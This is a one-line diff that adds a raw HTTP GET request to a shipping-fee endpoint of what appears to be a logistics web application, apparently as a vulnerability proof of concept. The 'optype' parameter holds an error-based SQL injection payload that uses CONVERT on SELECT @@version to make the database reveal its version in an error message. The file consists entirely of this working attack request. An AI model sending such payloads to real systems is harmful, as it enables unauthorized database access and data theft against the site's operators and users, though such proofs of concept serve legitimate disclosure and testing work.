@@ -1,0 +1,1 @@
+GET /MvcShipping/MsChFee/GetFeeOpRang?limit=25&optype=modOtherRecvFeeManagement'+AND+1%3dCONVERT(int,(SELECT+%40%40version))--&page=1&start=0 HTTP/1.1
